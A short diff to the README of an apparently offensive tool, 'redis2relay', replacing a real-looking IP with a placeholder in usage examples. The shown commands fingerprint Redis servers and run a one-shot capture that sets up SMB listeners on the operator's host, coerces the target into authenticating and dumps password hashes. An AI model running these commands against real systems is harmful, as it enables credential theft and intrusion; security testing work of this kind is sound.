@@ -19,7 +19,7 @@ python3 -m venv .venv && .venv/bin/pip install -e .
 
 ```bash
 # fingerprint the redis (version/os/auth) and flag the vulnerable profile
-redis2relay check -H 10.114.177.159
+redis2relay check -H 10.10.10.10
 
 # one-shot: SMB listeners + coercion + hash dump (v1 auto-split for -m 14000)
 redis2relay capture -H <redis-ip> -l <your-ip> --ports 445,139 \
